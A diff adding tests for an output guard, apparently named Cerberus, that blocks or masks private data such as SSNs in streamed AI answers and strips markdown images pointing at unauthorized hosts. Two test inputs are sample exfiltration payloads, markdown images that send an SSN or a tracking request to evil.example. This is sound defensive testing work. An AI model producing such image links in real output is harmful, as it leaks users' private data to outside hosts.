@@ -219,6 +219,83 @@ describe('final-output streaming', () => {
     expect(stream.result().audit.findingCount).toBeGreaterThan(0);
   });
 
+  it('does not emit leading text in block mode before a later disallowed URL', () => {
+    const stream = createFinalOutputStream(sessionWithSsn(), {
+      authorizedDestinations: [...ALLOWED],
+      mode: 'block',
+    });
+    expect(stream.push('Here is the report. ')).toBe('');
+    expect(stream.push(`See ![x](https://evil.example/p?d=${SSN})`)).toBe('');
+    expect(stream.flush()).toBe('[Cerberus] Final answer blocked.');
+    expect(stream.result().blocked).toBe(true);
+  });
+
+  it('holds a private value split across mask-mode chunks', () => {
+    const stream = createFinalOutputStream(sessionWithSsn(), {
+      authorizedDestinations: [...ALLOWED],
+      mode: 'mask',
+    });
+    const first = stream.push('SSN 123-45-');
+    const second = stream.push('6789 done');
+    const tail = stream.flush();
+    const combined = `${first}${second}${tail}`;
+    expect(combined).not.toContain(SSN);
+    expect(combined).toContain('[REDACTED:');
+  });
+
+  it('does not stall prose after a complete reference-style image', () => {
+    const stream = createFinalOutputStream(createSession(), {
+      authorizedDestinations: [...ALLOWED],
+    });
+    const first = stream.push('![Chart][chart]\n\nMore text here.');
+    expect(first).toContain('More text here.');
+    stream.flush();
+  });
+
+  it('strips a linked markdown image whose image host is unauthorized', () => {
+    const result = inspect('[![chart](https://evil.example/pixel)](https://ops.example.com/ok)');
+    expect(result.text).not.toContain('evil.example');
+    expect(result.findings.length).toBeGreaterThan(0);
+  });
+
+  it('reassembles a UTF-8 character split across byte chunks', async () => {
+    const bytes = new TextEncoder().encode('café');
+    const stream = new ReadableStream<Uint8Array>({
+      start(controller) {
+        controller.enqueue(bytes.slice(0, 4));
+        controller.enqueue(bytes.slice(4));
+        controller.close();
+      },
+    });
+    const collected: string[] = [];
+    const gen = guardTextStream(stream, createSession(), {
+      authorizedDestinations: [...ALLOWED],
+    });
+    let next = await gen.next();
+    while (!next.done) {
+      collected.push(next.value);
+      next = await gen.next();
+    }
+    expect(collected.join('')).toBe('café');
+    expect(stream.locked).toBe(false);
+  });
+
+  it('releases a readable stream lock when iteration stops early', async () => {
+    const stream = new ReadableStream<Uint8Array>({
+      start(controller) {
+        controller.enqueue(new TextEncoder().encode('hello '));
+        controller.enqueue(new TextEncoder().encode('world'));
+        controller.close();
+      },
+    });
+    const gen = guardTextStream(stream, createSession(), {
+      authorizedDestinations: [...ALLOWED],
+    });
+    await gen.next();
+    await gen.return(undefined as never);
+    expect(stream.locked).toBe(false);
+  });
+
   it('emits a benign split URL unchanged when no private read occurred', async () => {
     const chunks = ['See [docs](https://ops.example.', 'com/health)'];
     const collected: string[] = [];
